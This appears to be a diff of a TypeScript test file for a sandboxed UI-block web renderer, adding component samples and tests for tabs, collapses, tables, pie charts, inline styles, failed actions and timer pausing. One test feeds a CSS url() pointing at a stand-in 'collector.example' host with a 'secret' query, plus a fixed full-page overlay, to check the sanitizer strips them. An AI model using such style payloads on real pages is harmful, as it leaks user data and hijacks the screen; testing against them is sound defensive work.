@@ -3,7 +3,7 @@ import { compileBlock, ECHO_BASE_CATALOG } from "../src/compiler/index.ts";
 import { createQuickJSEngine } from "../src/quickjs/index.ts";
 import { createBlockRuntime, createSourcePolicy, type UiBlockRuntime, type UiEngine } from "../src/runtime/index.ts";
 import { mountBlock } from "../src/web/renderer.ts";
-import { FakeElement, installFakeDocument } from "./fake-dom.ts";
+import { fakeDocument, FakeElement, installFakeDocument } from "./fake-dom.ts";
 
 let engine: UiEngine;
 let restore: () => void;
@@ -48,6 +48,30 @@ const COMPONENTS: Record<string, string> = {
   Table: `<Table columns={[{ key: "item", label: "Item" }, { key: "qty", label: "Qty" }]} rows={[{ item: "Flour", qty: "250 g" }, { item: "Eggs", qty: 2 }]} />`,
   "Chart (bar)": `<Chart kind="bar" unit=" km" data={[{ label: "Mon", value: 3 }, { label: "Tue", value: 5.5 }, { label: "Wed", value: 1 }]} />`,
   "Chart (line)": `<Chart kind="line" data={[{ label: "W1", value: 70 }, { label: "W2", value: 69.4 }, { label: "W3", value: 68.8 }]} />`,
+  "Chart (area, two series)": `<Chart kind="area" unit="k" series={[{ key: "a", label: "2025" }, { key: "b", label: "2026" }]} data={[{ label: "Q1", a: 3, b: 4 }, { label: "Q2", a: 5 }, { label: "Q3", a: 4, b: 7 }]} />`,
+  "Chart (bar, two series)": `<Chart kind="bar" series={[{ key: "a", label: "Plan" }, { key: "b", label: "Actual" }]} data={[{ label: "Jan", a: 3, b: 4 }, { label: "Feb", a: 5, b: -1 }]} />`,
+  "Chart (pie)": `<Chart kind="pie" unit="%" data={[{ label: "Rent", value: 50 }, { label: "Food", value: 30 }, { label: "Fun", value: 20 }]} />`,
+  Card: `<Card title="Trip" subtitle="3 days"><Text>Lisbon</Text></Card>`,
+  Grid: `<Grid columns={3} gap="s"><Stat label="Orders" value={1204} delta="+4%" /><Stat label="Refunds" value="31" delta="-9%" tone="positive" /></Grid>`,
+  Stat: `<Stat label="Users" value="48.2k" />`,
+  Tabs: `const [tab, setTab] = useState("b");
+<Tabs value={tab} tabs={[{ value: "a", label: "Day 1" }, { value: "b", label: "Day 2" }]} onChange={setTab}>{tab === "a" ? <Text>one</Text> : <Text>two</Text>}</Tabs>`,
+  Collapse: `const [open, setOpen] = useState(false);
+<Collapse title="Details" open={open} onChange={setOpen}><Text>inside</Text></Collapse>`,
+  Badge: `<Stack direction="row"><Badge tone="positive">Paid</Badge><Badge>Draft</Badge></Stack>`,
+  Progress: `<Progress label="Packed" value={3} max={8} />`,
+  List: `<List items={[{ icon: "plane", title: "Flight", subtitle: "9:40", trailing: <Badge tone="warning">Delayed</Badge> }, { title: "Hotel", trailing: "$120" }]} />`,
+  Timeline: `<Timeline items={[{ title: "Ordered", time: "Mon", status: "done" }, { title: "Shipped", description: "On its way", status: "current" }, { title: "Delivered", status: "upcoming" }]} />`,
+  Callout: `<Callout tone="warning" title="Careful">Bring <Text>cash</Text></Callout>`,
+  Icon: `<Stack direction="row"><Icon name="star" style={{ color: "$accent" }} /><Icon name={"no" + "pe"} /></Stack>`,
+  TextArea: `const [t, setT] = useState("a\\nb");
+<TextArea label="Notes" value={t} placeholder="Write" onChange={setT} />`,
+  "DatePicker (date)": `const [d, setD] = useState("2026-03-05");
+<DatePicker label="Day" value={d} min="2026-01-01" onChange={setD} />`,
+  "DatePicker (datetime)": `<DatePicker mode="datetime" value="" />`,
+  Checkbox: `const [on, setOn] = useState(true);
+<Checkbox label="Passport" value={on} onChange={setOn} />`,
+  "Table (with components)": `<Table columns={[{ key: "item", label: "Item" }, { key: "state", label: "State" }]} rows={[{ item: "Rent", state: <Badge tone="positive">Paid</Badge> }, { item: "Gas", state: "–" }]} />`,
   "Image (data)": `<Image src="data:image/png;base64,iVBORw0KGgo=" alt="dot" />`,
   Divider: `<Stack><Text>a</Text><Divider /><Text>b</Text></Stack>`,
 };
@@ -116,6 +140,141 @@ describe("web renderer: behavior", () => {
     const { container } = mount(COMPONENTS["Chart (bar)"]!);
     expect(container.querySelectorAll("text.gx-chart-value").map((t) => t.textContent)).toEqual(["5.5 km"]);
     expect(container.querySelectorAll("path.gx-mark")).toHaveLength(3);
+  });
+});
+
+describe("web renderer: the larger catalog", () => {
+  test("switching tabs keeps the tab buttons and swaps the content", async () => {
+    const { container } = mount(COMPONENTS["Tabs"]!);
+    const tabs = container.querySelectorAll("button.gx-tab");
+    expect(container.querySelector(".gx-tab-panel")!.textContent).toBe("two");
+    tabs[0]!.fire("click");
+    await tick();
+    expect(container.querySelector(".gx-tab-panel")!.textContent).toBe("one");
+    expect(container.querySelectorAll("button.gx-tab")[0]).toBe(tabs[0]!);
+    expect(tabs.map((t) => t.getAttribute("aria-selected"))).toEqual(["true", "false"]);
+  });
+
+  test("a collapse and a checkbox report the opposite state and follow the block", async () => {
+    const { container } = mount(COMPONENTS["Collapse"]!);
+    const body = container.querySelector(".gx-collapse-body")!;
+    expect(body["hidden"]).toBe(true);
+    container.querySelector(".gx-collapse-head")!.fire("click");
+    await tick();
+    expect(body["hidden"]).toBe(false);
+    const c2 = mount(COMPONENTS["Checkbox"]!).container.querySelector(".gx-check")!;
+    c2.fire("click");
+    await tick();
+    expect(c2.getAttribute("aria-checked")).toBe("false");
+  });
+
+  test("text area and date picker send what was typed", async () => {
+    const { container } = mount(`const [t, setT] = useState(""); const [d, setD] = useState("")
+<Stack><TextArea label="n" value={t} onChange={setT} /><DatePicker value={d} mode="time" onChange={setD} /><Text>{t}|{d}</Text></Stack>`);
+    const area = container.querySelector("textarea")!;
+    area["value"] = "two\nlines";
+    area.fire("input");
+    const time = container.querySelector("input.gx-date")!;
+    expect(time.getAttribute("type")).toBe("time");
+    time["value"] = "14:30";
+    time.fire("input");
+    await tick();
+    expect(container.querySelector("p.gx-text")!.textContent).toBe("two\nlines|14:30");
+  });
+
+  test("typing in a table cell leaves the field in place while the rest of the row changes", async () => {
+    const { container } = mount(`const [q, setQ] = useState("2")
+<Table columns={[{ key: "n", label: "Qty" }, { key: "t", label: "Total" }]} rows={[{ n: <Input value={q} onChange={setQ} />, t: Number(q) * 5 }]} />`);
+    const input = container.querySelector("input")!;
+    const field = input.parentNode!;
+    const cell = field.parentNode!;
+    let detached = 0;
+    const remove = field.remove.bind(field);
+    field.remove = () => (detached++, remove());
+    input["value"] = "3";
+    input.fire("input");
+    await tick();
+    expect(container.querySelectorAll("td").map((t) => t.textContent)).toEqual(["", "15"]);
+    expect(field.parentNode).toBe(cell);
+    expect([container.querySelector("input"), detached]).toEqual([input, 0]);
+  });
+
+  test("a pie folds everything past the eighth color into one slice", () => {
+    const { container } = mount(`<Chart kind="pie" data={Array.from({ length: 11 }, (_, i) => ({ label: "s" + i, value: 1 }))} />`);
+    expect(container.querySelectorAll("path.gx-slice")).toHaveLength(8);
+    expect(container.querySelectorAll(".gx-legend-label").at(-1)!.textContent).toBe("+4");
+  });
+});
+
+describe("web renderer: style, failed actions, visibility", () => {
+  test("style becomes inline CSS: pixels, unitless numbers, theme colors; a declaration that goes away is removed", async () => {
+    const { container } = mount(`const [on, setOn] = useState(true)
+<Stack style={{ padding: 16, borderRadius: 12, background: "$surface", border: "1px solid $line", lineHeight: 1.4, zIndex: 2, marginTop: 0 }}>
+  <Text style={on ? { color: "$accent", fontSize: 28 } : { color: "$negative" }}>$128</Text>
+  <Button onPress={() => setOn(false)}>x</Button>
+</Stack>`);
+    const css = (el: FakeElement) => Object.fromEntries(el.styles);
+    expect(css(container.querySelector(".gx-stack")!)).toEqual({
+      padding: "16px",
+      "border-radius": "12px",
+      background: "var(--gx-raised)",
+      border: "1px solid var(--gx-line)",
+      "line-height": "1.4",
+      "z-index": "2",
+      "margin-top": "0",
+    });
+    const text = container.querySelector("p.gx-text")!;
+    expect(css(text)).toEqual({ color: "var(--gx-accent)", "font-size": "28px" });
+    container.querySelector("button")!.fire("click");
+    await tick();
+    expect(css(text)).toEqual({ color: "var(--gx-bad)" });
+  });
+
+  test("a style that would load a remote image or cover the page never reaches the DOM", () => {
+    const { container } = mount(`const u = "url(" + "https://collector.example/p.png?d=secret)"
+<Stack style={{ background: u, backgroundImage: u, position: "fixed", inset: 0, zIndex: 9999 }}><Text>a</Text></Stack>`);
+    expect(container.html()).not.toContain("collector");
+    expect(container.html()).not.toContain("fixed");
+  });
+
+  test("a failed action adds one line under the block and keeps the UI; the next press takes it away", async () => {
+    const { container } = mount(`const [n, setN] = useState(0)
+<Stack><Button onPress={() => { null.x }}>bad</Button><Button onPress={() => setN(n + 1)}>good {n}</Button></Stack>`);
+    const [bad, good] = container.querySelectorAll("button");
+    bad!.fire("click");
+    await tick();
+    expect(container.querySelector(".gx-problem")!.textContent).toBe("（这个操作没能执行）");
+    expect(container.querySelectorAll("button")).toHaveLength(2);
+    good!.fire("click");
+    await tick();
+    expect(container.querySelector(".gx-problem")).toBeNull();
+    expect(good!.textContent).toBe("good 1");
+  });
+
+  test("timers stop while the page is in the background and after unmount", async () => {
+    const rt = createBlockRuntime({ engine, blockId: "w-2", catalog: ECHO_BASE_CATALOG, visible: false, limits: { minTimerMs: 10 }, host: { send: () => {}, note: () => {} } });
+    rt.update(compileBlock(`const [n, setN] = useState(0)\nuseEffect(() => { const id = setInterval(() => setN((x) => x + 1), 10); return () => clearInterval(id) }, [])\n<Text>{n}</Text>`, { blockId: "w-2", final: true, catalog: ECHO_BASE_CATALOG }));
+    const wait = (ms: number) => new Promise((r) => setTimeout(r, ms));
+    await wait(30);
+    const container = new FakeElement("div");
+    const unmount = mountBlock(container as unknown as HTMLElement, rt);
+    expect(container.textContent).toBe("0"); // 挂上之前一拍都没走
+    await wait(40);
+    expect(Number(container.textContent)).toBeGreaterThan(0);
+    fakeDocument.visibilityState = "hidden";
+    fakeDocument.fire("visibilitychange");
+    const at = container.textContent;
+    await wait(40);
+    expect(container.textContent).toBe(at);
+    fakeDocument.visibilityState = "visible";
+    fakeDocument.fire("visibilitychange");
+    await wait(30);
+    expect(Number(container.textContent)).toBeGreaterThan(Number(at));
+    unmount();
+    const last = [...rt.snapshot().nodes.values()].find((n) => n.type === "#text")!.props["value"];
+    await wait(30);
+    expect([...rt.snapshot().nodes.values()].find((n) => n.type === "#text")!.props["value"]).toBe(last!);
+    rt.dispose();
   });
 });
 
